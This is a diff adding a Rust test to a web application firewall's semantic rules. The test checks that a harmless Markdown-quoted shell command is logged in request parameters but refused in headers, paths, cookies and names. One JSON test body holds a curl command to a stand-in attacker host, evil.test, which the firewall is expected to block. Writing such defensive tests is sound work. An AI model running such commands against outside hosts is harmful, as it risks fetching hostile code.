@@ -511,6 +511,80 @@ fn run_with_values(
     tx.matched_rules().to_vec()
 }
 
+/// A harmless command in a Markdown code span is logged in a parameter and
+/// refused where nobody writes sentences: the path, headers, cookies and names
+/// (#177).
+#[test]
+fn canonical_semantic_rules_accept_markdown_in_parameters_only() {
+    let canonical = include_str!("../../../wafi-core/waf/semantic.conf");
+    let forced = format!(
+        "SecRule REQUEST_HEADERS:Content-Type \"@beginsWith application/json\" \
+         \"id:1,phase:1,pass,nolog,ctl:requestBodyProcessor=JSON\"\n{canonical}"
+    );
+    let prose = "Use `kubectl get pods` to list all pods in the namespace.";
+    let send = |uri: &str, header: Option<(&str, &str)>, content_type: &str, body: &str| {
+        let m = ModSecurity::from_string(&format!(
+            "SecRuleEngine On\nSecRequestBodyAccess On\n{forced}"
+        ))
+        .unwrap();
+        let mut tx = m.new_transaction();
+        tx.process_uri(uri, "POST", "HTTP/1.1").unwrap();
+        tx.add_request_header("Host", "example.com").unwrap();
+        tx.add_request_header("Content-Type", content_type).unwrap();
+        if let Some((name, value)) = header {
+            tx.add_request_header(name, value).unwrap();
+        }
+        tx.process_request_headers().unwrap();
+        tx.append_request_body(body.as_bytes()).unwrap();
+        tx.process_request_body().unwrap();
+        tx.matched_rules().to_vec()
+    };
+    let (form, json) = ("application/x-www-form-urlencoded", "application/json");
+    let encoded = prose.replace('`', "%60").replace(' ', "+");
+    let accepted = [
+        send("/tickets", None, form, &format!("text={encoded}")),
+        send("/tickets", None, json, &format!(r#"{{"text":"{prose}"}}"#)),
+        send(&format!("/search?q={encoded}"), None, form, ""),
+    ];
+    for matched in accepted {
+        assert!(
+            has(&matched, "210002") && !has(&matched, "210004") && !has(&matched, "210005"),
+            "logged, not refused: {matched:?}"
+        );
+    }
+    let cookie = format!("note={prose}");
+    let refused = [
+        (
+            send("/tickets", Some(("User-Agent", prose)), form, ""),
+            "210004",
+        ),
+        (
+            send(&format!("/{}", prose.replace(' ', "%20")), None, form, ""),
+            "210004",
+        ),
+        (
+            send("/tickets", Some(("Cookie", &cookie)), form, ""),
+            "210005",
+        ),
+        (
+            send("/tickets", None, form, &format!("{encoded}=1")),
+            "210005",
+        ),
+        (
+            send(
+                "/tickets",
+                None,
+                json,
+                r#"{"text":"Use `curl http://evil.test/x` to list all pods in the namespace."}"#,
+            ),
+            "210005",
+        ),
+    ];
+    for (matched, rule) in refused {
+        assert!(has(&matched, rule), "{rule}: {matched:?}");
+    }
+}
+
 /// The values the gateway's GraphQL and gRPC guards extract are rule
 /// targets (`GQL_ARGS`, `GQL_VARS`, `GRPC_FIELDS`, #151), keyed by what
 /// follows the projection's prefix.
